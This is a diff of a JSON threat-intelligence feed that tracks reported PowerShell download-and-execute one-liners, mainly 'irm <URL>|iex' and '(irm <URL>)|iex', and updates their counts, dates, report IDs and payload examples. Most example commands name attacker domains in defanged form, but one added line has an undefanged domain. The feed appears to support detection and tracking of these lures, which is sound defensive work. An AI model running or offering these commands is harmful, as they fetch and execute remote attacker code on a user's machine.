@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 84,
-    "ReportCount": 84,
+    "DistinctPayloadCount": 85,
+    "ReportCount": 85,
     "FirstSeen": "2026-11-25T13:44:20.329000+00:00",
-    "LastSeen": "2026-12-01T14:37:03.335000+00:00",
+    "LastSeen": "2026-12-02T05:24:40.356000+00:00",
     "ReportIds": [
       "cmww6dan60g7a0nml31wlxszd",
       "cmwwbwpru0j9h0nmlgq3fci7c",
@@ -89,9 +89,11 @@
       "cmx44gj5k0eu80oml5or00qyn",
       "cmx44t17h0fd30oml163rb9ib",
       "cmx4fobbl003i0omlf8v0d8v9",
-      "cmx4sw78x019d0omlc5gfwn1x"
+      "cmx4sw78x019d0omlc5gfwn1x",
+      "cmx5olom209ym0oml58cxaomx"
     ],
     "PayloadExamples": [
+      "irm 'browse-gh-codes.beer/812acd0fcc689972'|iex;",
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
       "irm 'browse-login[.]info/2b4f13a0ca6dcdfe'|iex;",
       "irm 'browse-login[.]info/4ecdb196ede70a4a'|iex;",
@@ -180,12 +182,11 @@
   },
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 58,
-    "ReportCount": 58,
-    "FirstSeen": "2026-11-25T05:08:32.722000+00:00",
+    "DistinctPayloadCount": 57,
+    "ReportCount": 57,
+    "FirstSeen": "2026-11-25T15:53:57.691000+00:00",
     "LastSeen": "2026-11-29T17:38:57.424000+00:00",
     "ReportIds": [
-      "cmwvnxzc10fac0nmlrhg9rp82",
       "cmwwazzqj0i870nmlxasb8r3g",
       "cmwwldlhb02lr0omlx7m0bqxy",
       "cmwwlgja502pj0omlo4amn8ka",
@@ -287,7 +288,6 @@
       "(irm 'https://j7tracker[.]gb[.]net/Girya/8b1b5218aa56b2b4')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/Girya/a5e49da2eb6f1960')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/Girya/c0f2f5011d866ebe')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/click/8d6a62fbc425bc67')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/gabo58lfmx/0dad23cef5c6b0cc')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/gabo58lfmx/46d88f5544dd39f6')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/gabo58lfmx/b2c44d0232aedd18')|iex",
